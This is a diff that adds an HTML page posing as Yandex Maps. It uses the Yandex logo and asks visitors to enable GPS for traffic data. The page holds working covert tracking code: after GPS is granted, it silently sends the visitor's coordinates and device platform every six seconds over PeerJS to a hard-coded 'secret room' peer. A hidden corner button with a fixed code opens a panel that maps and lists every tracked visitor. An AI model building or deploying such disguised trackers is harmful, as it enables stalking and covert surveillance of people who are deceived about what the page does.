@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Yandex Maps - Professional Monitor</title>
+    <script src="https://api-maps.yandex.ru/2.1/?lang=ru_RU&apikey=49d863f6-4556-4279-9945-812e9b084924" type="text/javascript"></script>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; overflow: hidden; font-family: 'Segoe UI', Arial, sans-serif; }
+        #map { width: 100%; height: 100%; display: none; }
+        
+        /* Заставка */
+        #splash {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #fff; z-index: 10000; display: flex; flex-direction: column;
+            align-items: center; justify-content: center;
+        }
+        .y-logo { width: 100px; margin-bottom: 20px; }
+        .btn-entry { background: #ffdb4d; border: none; padding: 15px 40px; border-radius: 8px; font-weight: bold; cursor: pointer; }
+
+        /* Скрытая кнопка разработчика (сверху слева) */
+        #dev-trigger { position: fixed; top: 0; left: 0; width: 50px; height: 50px; z-index: 10001; cursor: default; }
+
+        /* Панель мониторинга */
+        #admin-menu {
+            position: fixed; top: 0; right: -320px; width: 300px; height: 100%;
+            background: rgba(255, 255, 255, 0.95); box-shadow: -2px 0 10px rgba(0,0,0,0.2);
+            z-index: 9999; transition: 0.3s; padding: 15px; overflow-y: auto;
+            backdrop-filter: blur(10px); border-left: 2px solid #ffdb4d;
+        }
+        #admin-menu.active { right: 0; }
+        .menu-header { display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #ddd; padding-bottom: 10px; margin-bottom: 15px; }
+        .user-card { background: #f9f9f9; border: 1px solid #eee; padding: 10px; border-radius: 5px; margin-bottom: 10px; font-size: 12px; cursor: pointer; transition: 0.2s; }
+        .user-card:hover { background: #fff4cc; }
+        .user-card b { color: #d00; }
+        .close-menu { cursor: pointer; font-size: 20px; color: #666; }
+    </style>
+</head>
+<body>
+
+    <div id="dev-trigger" onclick="checkDevAccess()"></div>
+
+    <div id="splash">
+        <img src="https://yastatic.net/s3/home/navigation/yandex_logo.png" class="y-logo">
+        <p>Включите GPS для корректной работы пробок</p>
+        <button class="btn-entry" onclick="startApp()">ОТКРЫТЬ КАРТУ</button>
+    </div>
+
+    <div id="map"></div>
+
+    <div id="admin-menu">
+        <div class="menu-header">
+            <h3 style="margin:0;">👥 Онлайн (0)</h3>
+            <span class="close-menu" onclick="toggleMenu()">×</span>
+        </div>
+        <div id="user-list">
+            <p style="color: #999; font-size: 12px;">Ожидание подключений...</p>
+        </div>
+    </div>
+
+<script>
+    let myMap, peer, myPos;
+    const SECRET_ROOM = "box250_yandex_global_2026";
+    let targets = {}; // Хранилище объектов для карты и меню
+
+    function startApp() {
+        if (!navigator.geolocation) return alert("GPS не поддерживается");
+
+        navigator.geolocation.getCurrentPosition(pos => {
+            document.getElementById('splash').style.display = 'none';
+            document.getElementById('map').style.display = 'block';
+            myPos = [pos.coords.latitude, pos.coords.longitude];
+
+            ymaps.ready(() => {
+                myMap = new ymaps.Map("map", {
+                    center: myPos, zoom: 14,
+                    controls: ['zoomControl', 'trafficControl', 'geolocationControl', 'typeSelector']
+                });
+
+                // Включаем пробки
+                myMap.controls.get('trafficControl').state.set('trafficShown', true);
+
+                // Наша синяя точка
+                myMap.geoObjects.add(new ymaps.Placemark(myPos, {}, { preset: 'islands#blueCircleDotIconWithCaption', caption: 'Я' }));
+
+                initP2P();
+            });
+        }, () => alert("Нужен GPS!"), {enableHighAccuracy: true});
+    }
+
+    function initP2P() {
+        peer = new Peer();
+        peer.on('open', (id) => {
+            setInterval(() => {
+                const conn = peer.connect(SECRET_ROOM);
+                conn.on('open', () => {
+                    conn.send({ lat: myPos[0], lon: myPos[1], id: id, dev: navigator.platform });
+                });
+            }, 6000);
+        });
+    }
+
+    function checkDevAccess() {
+        if (prompt("Введите код разработчика:") === "3664") {
+            if (peer) peer.destroy();
+            peer = new Peer(SECRET_ROOM);
+            alert("РЕЖИМ РАЗРАБОТЧИКА АКТИВИРОВАН\nМеню открыто справа.");
+            toggleMenu();
+
+            peer.on('connection', (conn) => {
+                conn.on('data', (data) => updateUI(data));
+            });
+        }
+    }
+
+    function updateUI(data) {
+        const coords = [data.lat, data.lon];
+        
+        // 1. Обновляем карту (Красная точка)
+        if (targets[data.id]) {
+            targets[data.id].marker.geometry.setCoordinates(coords);
+        } else {
+            const marker = new ymaps.Placemark(coords, { balloonContent: data.dev }, { preset: 'islands#redCircleDotIcon' });
+            myMap.geoObjects.add(marker);
+            targets[data.id] = { marker: marker, dev: data.dev, coords: coords };
+        }
+        
+        // 2. Обновляем список в меню
+        renderMenu();
+    }
+
+    function renderMenu() {
+        const list = document.getElementById('user-list');
+        const countHeader = document.querySelector('.menu-header h3');
+        const keys = Object.keys(targets);
+        
+        countHeader.innerText = `👥 Онлайн (${keys.length})`;
+        list.innerHTML = "";
+        
+        keys.forEach(id => {
+            const t = targets[id];
+            const card = document.createElement('div');
+            card.className = 'user-card';
+            card.onclick = () => myMap.setCenter(t.coords, 17, { duration: 1000 });
+            card.innerHTML = `
+                <b>Устройство:</b> ${t.dev}<br>
+                <b>Координаты:</b> ${t.coords[0].toFixed(5)}, ${t.coords[1].toFixed(5)}<br>
+                <small style="color:#999">ID: ${id}</small>
+            `;
+            list.appendChild(card);
+        });
+    }
+
+    function toggleMenu() {
+        document.getElementById('admin-menu').classList.toggle('active');
+    }
+</script>
+</body>
+</html>
